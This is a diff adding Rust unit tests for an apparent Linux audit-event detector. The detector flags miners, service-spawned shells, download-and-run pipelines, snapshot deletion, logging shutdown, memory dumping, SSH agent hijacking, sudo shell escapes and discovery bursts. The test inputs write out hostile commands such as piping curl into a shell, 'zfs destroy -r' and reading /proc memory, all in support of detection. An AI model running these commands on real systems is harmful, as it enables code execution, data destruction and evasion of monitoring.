@@ -1,0 +1,172 @@
+use super::*;
+use serde_json::json;
+
+fn run(e: &mut Execs, t: f64, pid: i64, ppid: i64, exe: &str, parent: &str, argv: &[&str]) -> Vec<Finding> {
+    run_as(e, t, pid, ppid, exe, parent, argv, json!({"auid": 1000, "ses": 3}))
+}
+
+fn run_as(e: &mut Execs, t: f64, pid: i64, ppid: i64, exe: &str, parent: &str, argv: &[&str], more: Value) -> Vec<Finding> {
+    let mut sc = json!({"success": "yes", "pid": pid, "ppid": ppid, "uid": 0, "exe": exe, "SPAWNED_BY": {"exe": parent, "pid": ppid}});
+    for (k, v) in more.as_object().unwrap() {
+        sc[k] = v.clone();
+    }
+    let argv: Vec<String> = argv.iter().map(|a| laurel_encode(a.as_bytes())).collect();
+    let ev = json!({"SYSCALL": sc, "EXECVE": {"ARGV": argv}, "CWD": {"cwd": "/tmp/w"}});
+    e.event(ev.as_object().unwrap(), &format!("{}:1", t), t)
+}
+
+fn dets(f: Vec<Finding>) -> Vec<&'static str> {
+    f.iter().map(|x| x.det).collect()
+}
+
+/// One command line in a fresh state.
+fn one(exe: &str, argv: &[&str]) -> Vec<&'static str> {
+    dets(run(&mut Execs::new(), 1.0, 50, 40, exe, "/usr/bin/bash", argv))
+}
+
+#[test]
+fn names() {
+    for (a, b) in [("vim.basic", "vim"), ("python3.14", "python"), ("nc.openbsd", "nc"), ("ksh93", "ksh"), ("7z", "7z"), ("123", "123")] {
+        assert_eq!(stem(a), b);
+    }
+    assert_eq!(program("/bin/busybox", "-sh"), "sh");
+    assert_eq!(program("/usr/bin/dash", "vim"), "dash");
+}
+
+#[test]
+fn miners() {
+    assert_eq!(one("/tmp/x", &["x", "-o", "stratum+tcp://192.0.2.1:3333", "-u", "w"]), ["DET-098"]);
+    assert_eq!(one("/tmp/x", &["x", "--donate-level", "1"]), ["DET-098"]);
+    assert!(one("/usr/bin/grep", &["grep", "stratum+tcp://", "f"]).is_empty());
+    assert!(one("/usr/bin/gcc", &["gcc", "-o", "pooling", "a.c"]).is_empty());
+}
+
+#[test]
+fn service_shells() {
+    let mut e = Execs::new();
+    let svc = json!({"auid": 4294967295i64, "ses": 4294967295i64, "LABELS": ["app_server"]});
+    assert_eq!(dets(run_as(&mut e, 1.0, 5, 4, "/usr/bin/dash", "/usr/bin/java", &["sh", "-c", "id"], svc.clone())), ["DET-100"]);
+    assert_eq!(dets(run_as(&mut e, 1.0, 6, 4, "/usr/bin/curl", "/usr/bin/java", &["curl", "http://192.0.2.1/x"], svc.clone())), ["DET-100"]);
+    assert!(run_as(&mut e, 5.0, 7, 4, "/usr/bin/id", "/usr/bin/java", &["id"], svc).is_empty());
+    // a developer's session, a service without the label
+    assert!(run_as(&mut e, 9.0, 8, 4, "/usr/bin/dash", "/usr/bin/node", &["sh", "-c", "id"], json!({"auid": 1000, "LABELS": ["app_server"]})).is_empty());
+    assert!(run_as(&mut e, 9.0, 9, 4, "/usr/bin/dash", "/usr/bin/x", &["sh", "-c", "id"], json!({"auid": 4294967295i64})).is_empty());
+}
+
+#[test]
+fn download_and_run() {
+    for t in ["curl -s http://x/a | sh", "wget -qO- http://x/a | sudo bash -s -- -y", "sh -c \"$(curl -fsSL http://x/a)\"", "bash <(curl -s http://x)",
+              "curl http://x/a | base64 -d | bash", "eval \"$(wget -O- http://x)\"", "curl http://x | python3 -", "cd /tmp; curl x | /bin/sh; id"] {
+        assert_eq!(one("/usr/bin/bash", &["bash", "-c", t]), ["DET-107"], "{}", t);
+    }
+    for t in ["curl -s http://x/a -o f", "curl http://x | jq .", "curl http://x | sha256sum", "echo a | sh", "wget x; ls | sort", "curl x | python3 tool.py",
+              "curl x | grep sh"] {
+        assert!(one("/usr/bin/bash", &["bash", "-c", t]).is_empty(), "{}", t);
+    }
+    // a pipeline typed in a shell: two children of it, in either order
+    for swap in [false, true] {
+        let mut e = Execs::new();
+        let mut a = vec![("/usr/bin/curl", vec!["curl", "http://x"]), ("/usr/bin/bash", vec!["bash"])];
+        if swap { a.reverse(); }
+        assert!(run(&mut e, 10.0, 11, 10, a[0].0, "/usr/bin/bash", &a[0].1).is_empty());
+        assert_eq!(dets(run(&mut e, 10.1, 12, 10, a[1].0, "/usr/bin/bash", &a[1].1)), ["DET-107"]);
+    }
+    let mut e = Execs::new();
+    run(&mut e, 10.0, 11, 10, "/usr/bin/curl", "/usr/bin/bash", &["curl", "http://x"]);
+    assert!(run(&mut e, 10.1, 12, 99, "/usr/bin/bash", "/usr/bin/bash", &["bash"]).is_empty()); // another parent
+    assert!(run(&mut e, 10.1, 13, 10, "/usr/bin/bash", "/usr/bin/bash", &["bash", "x.sh"]).is_empty()); // a script
+    assert_eq!(dets(run(&mut e, 10.2, 14, 10, "/usr/bin/sudo", "/usr/bin/bash", &["sudo", "-u", "root", "bash", "-s"])), ["DET-107"]);
+    assert!(run(&mut e, 12.0, 15, 10, "/usr/bin/bash", "/usr/bin/bash", &["bash"]).is_empty()); // too late
+}
+
+#[test]
+fn downloaded_file() {
+    let mut e = Execs::new();
+    let f = |exe: &str, p: &str| json!({"SYSCALL": {"exe": exe}, "CWD": {"cwd": "/tmp/w"}, "PATH": [{"name": p, "nametype": "CREATE"}]});
+    e.file_created(f("/usr/bin/curl", "a").as_object().unwrap(), "1.0:9", 1.0);
+    e.file_created(f("/usr/bin/cp", "/tmp/w/b").as_object().unwrap(), "1.0:9", 1.0);
+    let r = run(&mut e, 60.0, 5, 4, "/tmp/w/a", "/usr/bin/bash", &["./a"]);
+    assert_eq!(r[0].det, "DET-107");
+    assert_eq!(Value::Object(r[0].objects[0].1.clone()), json!({"Type": "File", "Tool": "curl", "Path": "/tmp/w/a", "DownloadEvent": "1.0:9"}));
+    assert_eq!(dets(run(&mut e, 60.0, 5, 4, "/usr/bin/bash", "/usr/bin/bash", &["sh", "-x", "a"])), ["DET-107"]);
+    assert!(run(&mut e, 60.0, 5, 4, "/tmp/w/b", "/usr/bin/bash", &["./b"]).is_empty());
+    assert!(run(&mut e, 9999.0, 5, 4, "/tmp/w/a", "/usr/bin/bash", &["./a"]).is_empty());
+}
+
+#[test]
+fn backups_services_memory() {
+    assert_eq!(one("/usr/sbin/lvm", &["lvremove", "-f", "vg/s"]), ["DET-106"]);
+    assert_eq!(one("/usr/sbin/lvm", &["lvm", "lvremove", "-f", "vg/s"]), ["DET-106"]);
+    assert_eq!(one("/usr/bin/btrfs", &["btrfs", "subvolume", "delete", "/.snap/1"]), ["DET-106"]);
+    assert_eq!(one("/usr/sbin/zfs", &["zfs", "destroy", "-r", "p@s"]), ["DET-106"]);
+    assert!(one("/usr/sbin/zfs", &["zfs", "list"]).is_empty() && one("/usr/bin/btrfs", &["btrfs", "subvolume", "list", "/"]).is_empty());
+    assert_eq!(one("/usr/bin/systemctl", &["systemctl", "--now", "disable", "rsyslog.service"]), ["DET-109"]);
+    assert_eq!(one("/usr/bin/systemctl", &["systemctl", "stop", "x", "falco-modern-bpf"]), ["DET-109"]);
+    assert_eq!(one("/usr/bin/bash", &["/bin/sh", "/usr/sbin/service", "rsyslog", "stop"]), ["DET-109"]);
+    assert!(one("/usr/bin/systemctl", &["systemctl", "restart", "rsyslog"]).is_empty() && one("/usr/bin/systemctl", &["systemctl", "stop", "cups"]).is_empty());
+    assert_eq!(one("/usr/bin/bash", &["/bin/sh", "/usr/bin/gcore", "812"]), ["DET-114"]);
+    assert_eq!(one("/usr/bin/dd", &["dd", "if=/proc/812/mem", "of=x"]), ["DET-114"]);
+    assert!(one("/usr/bin/cat", &["cat", "/proc/meminfo"]).is_empty() && one("/usr/bin/ls", &["ls", "-l", "/proc/812/mem"]).is_empty());
+}
+
+#[test]
+fn ssh() {
+    let d = |a: &[&str]| ssh_destination(&a.iter().map(|s| s.to_string()).collect::<Vec<_>>());
+    assert_eq!(d(&["-p", "22", "-vA", "bob@h1", "id"]), Some((Some("bob".into()), "h1".into())));
+    assert_eq!(d(&["-lbob", "-oX=y", "h2"]), Some((Some("bob".into()), "h2".into())));
+    assert_eq!(d(&["ssh://u@h3:22"]), Some((Some("u".into()), "h3:22".into())));
+    assert!(d(&["-V"]).is_none() && d(&["-G", "h"]).is_none() && d(&[]).is_none());
+    assert_eq!(one("/usr/bin/ssh", &["ssh", "h"]), ["DET-112"]);
+    // an agent socket under another user's /run/user directory
+    let ev = |sock: &str| json!({"SYSCALL": {"success": "yes", "pid": 5, "ppid": 4, "uid": 0, "auid": 1000, "exe": "/usr/bin/ssh-add"},
+                                 "EXECVE": {"ARGV": ["ssh-add", "-l"], "ENV": {"SSH_AUTH_SOCK": sock}}});
+    let mut e = Execs::new();
+    assert_eq!(dets(e.event(ev("/run/user/1001/ssh").as_object().unwrap(), "1.0:1", 1.0)), ["DET-113"]);
+    assert!(e.event(ev("/run/user/1000/ssh").as_object().unwrap(), "1.0:1", 1.0).is_empty()); // sudo -E: their own
+}
+
+#[test]
+fn sudo_escape() {
+    let mut e = Execs::new();
+    assert!(run(&mut e, 1.0, 20, 10, "/usr/bin/sudo", "/usr/bin/bash", &["sudo", "vim", "f"]).is_empty());
+    assert!(run(&mut e, 1.1, 21, 20, "/usr/bin/vim.basic", "/usr/bin/sudo", &["vim", "f"]).is_empty());
+    assert_eq!(dets(run(&mut e, 5.0, 22, 21, "/usr/bin/bash", "/usr/bin/vim.basic", &["/bin/bash", "-c", "sh"])), ["DET-115"]);
+    // man -> less -> shell
+    run(&mut e, 6.0, 31, 30, "/usr/bin/man", "/usr/bin/sudo", &["man", "ls"]);
+    run(&mut e, 6.1, 32, 31, "/usr/bin/less", "/usr/bin/man", &["less"]);
+    assert_eq!(dets(run(&mut e, 7.0, 33, 32, "/usr/bin/dash", "/usr/bin/less", &["sh", "-c", "sh"])), ["DET-115"]);
+    // env becomes a shell in the same process; a script run through env is ordinary
+    run(&mut e, 8.0, 41, 40, "/usr/bin/env", "/usr/bin/sudo", &["env", "bash"]);
+    assert_eq!(dets(run(&mut e, 8.1, 41, 40, "/usr/bin/bash", "/usr/bin/env", &["bash"])), ["DET-115"]);
+    run(&mut e, 9.0, 51, 50, "/usr/bin/env", "/usr/bin/sudo", &["env", "bash", "x.sh"]);
+    assert!(run(&mut e, 9.1, 51, 50, "/usr/bin/bash", "/usr/bin/env", &["bash", "x.sh"]).is_empty());
+    // sudo bash, and vim without sudo
+    assert!(run(&mut e, 9.0, 61, 60, "/usr/bin/bash", "/usr/bin/sudo", &["bash"]).is_empty());
+    run(&mut e, 9.0, 71, 70, "/usr/bin/vim.basic", "/usr/bin/bash", &["vim"]);
+    assert!(run(&mut e, 9.1, 72, 71, "/usr/bin/bash", "/usr/bin/vim.basic", &["bash"]).is_empty());
+}
+
+#[test]
+fn discovery_burst() {
+    let mut e = Execs::new();
+    let cmds: &[&[&str]] = &[&["id"], &["whoami"], &["uname", "-a"], &["hostname"], &["ps", "aux"], &["ss", "-ltn"], &["cat", "/etc/passwd"]];
+    for _ in 0..3 {
+        for c in cmds {
+            assert!(run(&mut e, 5.0, 5, 4, &format!("/usr/bin/{}", c[0]), "/usr/bin/bash", c).is_empty());
+        }
+    }
+    let r = run(&mut e, 6.0, 5, 4, "/usr/bin/find", "/usr/bin/bash", &["find", "/", "-perm", "-4000"]);
+    assert_eq!(r[0].det, "DET-111");
+    assert_eq!(r[0].objects[0].1["Count"], 8);
+    assert!(run(&mut e, 7.0, 5, 4, "/usr/bin/w", "/usr/bin/bash", &["w"]).is_empty()); // once a window
+}
+
+#[test]
+fn other_shapes() {
+    let mut e = Execs::new();
+    for v in [json!({}), json!({"SYSCALL": 1}), json!({"SYSCALL": {"success": "no", "exe": "/x"}}), json!({"SYSCALL": {"success": "yes", "exe": 5}}),
+              json!({"SYSCALL": {"success": "yes", "exe": "/usr/bin/ssh", "pid": 1, "ppid": 1, "uid": 0}, "EXECVE": {"ARGV": [1, null]}}),
+              json!({"SYSCALL": {"success": "yes", "exe": "/usr/bin/systemctl", "pid": 1, "ppid": 1, "uid": 0}, "EXECVE": {"ARGV": ["systemctl"]}})] {
+        assert!(e.event(v.as_object().unwrap(), "x", 0.0).is_empty());
+    }
+}
